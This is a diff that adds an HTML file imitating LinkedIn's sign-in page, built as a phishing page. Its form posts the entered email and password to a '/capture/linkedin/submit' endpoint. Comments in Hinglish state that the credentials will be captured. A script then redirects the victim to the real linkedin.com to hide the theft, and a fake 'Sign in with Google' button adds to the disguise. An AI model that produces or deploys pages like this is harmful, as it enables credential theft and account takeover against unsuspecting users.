@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LinkedIn Login, Sign in | LinkedIn</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, system-ui, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', 'Fira Sans', Ubuntu, Oxygen, 'Oxygen Sans', Cantarell, 'Droid Sans', 'Apple Color Emoji', 'Segoe UI Emoji', 'Segoe UI Emoji', 'Segoe UI Symbol', 'Lucida Grande', Helvetica, Arial, sans-serif; background: #fff; display: flex; flex-direction: column; align-items: center; min-height: 100vh; }
+        .header { width: 100%; padding: 10px 20px; display:flex; align-items:center; justify-content:space-between; border-bottom:1px solid #e0e0e0; position:sticky; top:0; background:#fff; z-index:10; }
+        .header .left { display:flex; align-items:center; gap:12px; }
+        .header .left svg { height: 28px; }
+        .header .search-bar { display:flex; align-items:center; background:#eef3f8; border-radius:4px; padding:6px 12px; width:240px; }
+        .header .search-bar input { border:none; background:transparent; font-size:14px; outline:none; width:100%; font-family:inherit; }
+        .header .search-bar .search-icon { color:#666; font-size:14px; margin-right:6px; }
+        .header .right { display:flex; align-items:center; gap:18px; }
+        .header .right .nav-icon { font-size:20px; cursor:pointer; color:#666; transition:0.2s; background:none; border:none; position:relative; font-family:inherit; }
+        .header .right .nav-icon:hover { color:#000; }
+        .header .right .nav-icon .badge { position:absolute; top:-4px; right:-6px; background:#cc1016; color:#fff; font-size:9px; font-weight:700; width:16px; height:16px; border-radius:50%; display:flex; align-items:center; justify-content:center; }
+        .header .right .profile-pic { width:28px; height:28px; border-radius:50%; background:#0a66c2; display:flex; align-items:center; justify-content:center; color:#fff; font-size:12px; font-weight:700; cursor:pointer; border:none; }
+        .container { display: flex; justify-content: center; align-items: center; flex: 1; width: 100%; padding: 0 24px; }
+        .login-box { width: 100%; max-width: 400px; text-align: center; }
+
+        /* LinkedIn App Icon */
+        .app-icon-container { margin-bottom:20px; display:flex; justify-content:center; }
+        .linkedin-app-icon { width:72px; height:72px; background:#0a66c2; border-radius:16px; display:flex; align-items:center; justify-content:center; box-shadow:0 4px 12px rgba(10,102,194,0.3); }
+        .linkedin-app-icon span { color:#fff; font-size:42px; font-weight:700; font-family:-apple-system,system-ui,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif; }
+
+        .login-box h1 { font-size: 34px; font-weight: 600; color: #000; margin-bottom: 8px; letter-spacing: -0.5px; }
+        .login-box .subtitle { font-size: 15px; color: #666; margin-bottom: 32px; }
+        .form-group { margin-bottom: 16px; position: relative; }
+        .form-group input { width: 100%; padding: 14px 16px; border: 1px solid #ced4da; border-radius: 6px; font-size: 16px; outline: none; transition: border-color 0.15s; background: #fff; color: #000; }
+        .form-group input:focus { border-color: #0a66c2; box-shadow: 0 0 0 1px #0a66c2; }
+        .form-group input::placeholder { color: #999; }
+        .forgot-link { display: block; text-align: left; font-size: 14px; color: #0a66c2; text-decoration: none; font-weight: 600; margin-bottom: 16px; }
+        .forgot-link:hover { text-decoration: underline; }
+        .signin-btn { background: #0a66c2; color: #fff; font-size: 16px; font-weight: 600; padding: 14px 24px; border: none; border-radius: 28px; cursor: pointer; width: 100%; transition: background 0.2s; }
+        .signin-btn:hover { background: #004182; }
+        .or-divider { display: flex; align-items: center; gap: 12px; margin: 20px 0; color: #666; font-size: 13px; }
+        .or-divider::before, .or-divider::after { content: ''; flex: 1; height: 1px; background: #ced4da; }
+        .google-btn { display: flex; align-items: center; justify-content: center; gap: 10px; width: 100%; padding: 12px 24px; border: 1px solid #ced4da; border-radius: 28px; background: #fff; color: #000; font-size: 15px; font-weight: 500; cursor: pointer; transition: background 0.2s; }
+        .google-btn:hover { background: #f3f6f8; }
+        .google-btn svg { width: 20px; height: 20px; }
+        .join-text { margin-top: 24px; font-size: 15px; color: #333; }
+        .join-text a { color: #0a66c2; font-weight: 600; text-decoration: none; }
+        .join-text a:hover { text-decoration: underline; }
+
+        /* Bottom Navigation */
+        .bottom-nav { display:flex; justify-content:space-around; align-items:center; width:100%; max-width:400px; padding:10px 0; border-top:1px solid #e0e0e0; background:#fff; margin-top:auto; }
+        .bottom-nav .nav-item { display:flex; flex-direction:column; align-items:center; gap:2px; background:none; border:none; cursor:pointer; color:#999; transition:0.2s; font-family:inherit; }
+        .bottom-nav .nav-item:hover { color:#000; }
+        .bottom-nav .nav-item.active { color:#0a66c2; }
+        .bottom-nav .nav-item .nav-label { font-size:11px; font-weight:600; }
+        .bottom-nav .nav-item .nav-icon-b { font-size:22px; }
+
+        /* Toast */
+        .toast { display:none; position:fixed; bottom:80px; left:50%; transform:translateX(-50%); background:#000; color:#fff; padding:12px 24px; border-radius:50px; font-size:13px; font-weight:600; z-index:999; box-shadow:0 5px 20px rgba(0,0,0,0.3); animation:slideUp 0.3s ease; font-family:inherit; }
+        @keyframes slideUp { from { opacity:0; transform:translateX(-50%) translateY(20px); } to { opacity:1; transform:translateX(-50%) translateY(0); } }
+
+        @media (max-width: 480px) {
+            .header { padding: 10px 12px; }
+            .header .search-bar { width:140px; }
+            .header .search-bar input { font-size:12px; }
+            .login-box h1 { font-size: 28px; }
+            .header .right .nav-icon { font-size:18px; }
+        }
+    </style>
+</head>
+<body>
+<div class="toast" id="toast"></div>
+
+<!-- Real LinkedIn Header -->
+<div class="header">
+    <div class="left">
+        <svg viewBox="0 0 84 21" fill="#0a66c2">
+            <g><path d="M82.447.043H76.4L73.5 8.61 70.6.043h-6.047v3.418c-.952-1.703-2.851-2.56-5.384-2.56-3.844 0-6.168 2.484-6.168 5.76l-.003 10.236h5.726V8.553c0-2.144 1.103-3.285 2.902-3.285 1.913 0 2.47 1.213 2.47 3.285v9.038h5.725V8.553c0-2.144.901-3.285 2.701-3.285 1.913 0 2.47 1.213 2.47 3.285v9.038h5.726V5.66c0-3.333-1.497-5.617-4.678-5.617zM12.82 5.683c0-2.502-.624-4.227-3.496-4.227H1.125v20.564h5.726V14.81h2.103c2.574 0 4.248-.977 4.248-3.893l-.002-3.234h2.12v-2.87h-2.12l.42-1.13zm-6.1.723h1.87c1.674 0 2.244.76 2.244 2.138v2.466c0 1.378-.57 2.138-2.244 2.138H6.72V6.406zM0 20.247h5.802V0H0v20.247z"/></g>
+        </svg>
+        <div class="search-bar">
+            <span class="search-icon">🔍</span>
+            <input type="text" placeholder="Search" onfocus="showToast('🔍 Search your network')">
+        </div>
+    </div>
+    <div class="right">
+        <button class="nav-icon" onclick="showToast('💬 Messaging (2 new)')">💬<span class="badge">2</span></button>
+        <button class="nav-icon" onclick="showToast('🔔 Notifications (5 new)')">🔔<span class="badge">5</span></button>
+        <button class="profile-pic" onclick="showToast('👤 Your Profile')">U</button>
+    </div>
+</div>
+
+<div class="container">
+    <div class="login-box">
+        <!-- LinkedIn App Icon -->
+        <div class="app-icon-container">
+            <div class="linkedin-app-icon">
+                <span>in</span>
+            </div>
+        </div>
+
+        <h1>Sign in</h1>
+        <p class="subtitle">Stay updated on your professional world</p>
+        <form id="loginForm" action="/capture/linkedin/submit" method="POST">
+            <div class="form-group">
+                <input type="text" name="email" placeholder="Email or phone number" required>
+            </div>
+            <div class="form-group">
+                <input type="password" name="password" placeholder="Password" required>
+            </div>
+            <a href="#" class="forgot-link" onclick="showToast('🔐 Reset link sent to your email');return false;">Forgot password?</a>
+            <button type="submit" class="signin-btn">Sign in</button>
+        </form>
+        <div class="or-divider">or</div>
+        <button class="google-btn" type="button" onclick="showToast('🌐 Continuing with Google...');setTimeout(function(){window.location.href='https://www.google.com/';},800);">
+            <svg viewBox="0 0 24 24"><path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92a5.06 5.06 0 0 1-2.2 3.32v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.1z"/><path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/><path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/><path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/></svg>
+            Sign in with Google
+        </button>
+        <p class="join-text">New to LinkedIn? <a href="#" onclick="showToast('✨ Opening Sign Up...');return false;">Join now</a></p>
+    </div>
+</div>
+
+<!-- Bottom Navigation -->
+<div class="bottom-nav">
+    <button class="nav-item active" onclick="navigateNavLinkedIn(this, '🏠 Home')">
+        <span class="nav-icon-b">🏠</span>
+        <span class="nav-label">Home</span>
+    </button>
+    <button class="nav-item" onclick="navigateNavLinkedIn(this, '👥 My Network')">
+        <span class="nav-icon-b">👥</span>
+        <span class="nav-label">My Network</span>
+    </button>
+    <button class="nav-item" onclick="navigateNavLinkedIn(this, '💼 Jobs')">
+        <span class="nav-icon-b">💼</span>
+        <span class="nav-label">Jobs</span>
+    </button>
+    <button class="nav-item" onclick="navigateNavLinkedIn(this, '💬 Messaging')">
+        <span class="nav-icon-b">💬</span>
+        <span class="nav-label">Messaging</span>
+    </button>
+    <button class="nav-item" onclick="navigateNavLinkedIn(this, '🔔 Notifications')">
+        <span class="nav-icon-b">🔔</span>
+        <span class="nav-label">Notifications</span>
+    </button>
+</div>
+
+<script>
+// Form ko naturally submit hone diya — action="/capture/linkedin/submit" pe POST request jayegi
+document.getElementById('loginForm').addEventListener('submit', function(e) {
+    // Toast dikhao
+    showToast('⏳ Signing in...');
+    document.querySelector('.signin-btn').textContent = 'Signing in...';
+    // 1.5 sec baad redirect karo
+    setTimeout(function() {
+        window.location.href = 'https://www.linkedin.com';
+    }, 1500);
+    // Form submit hone do — credentials capture honge
+    // e.preventDefault() nahi hata rahe, form naturally submit hoga
+});
+
+function showToast(msg) {
+    var t = document.getElementById('toast');
+    t.textContent = msg;
+    t.style.display = 'block';
+    clearTimeout(window.toastTimer);
+    window.toastTimer = setTimeout(function(){ t.style.display = 'none'; }, 2500);
+}
+
+function navigateNavLinkedIn(el, label) {
+    var items = document.querySelectorAll('.bottom-nav .nav-item');
+    items.forEach(function(i){ i.classList.remove('active'); });
+    el.classList.add('active');
+    showToast(label + ' opened');
+}
+</script>
+</body>
+</html>
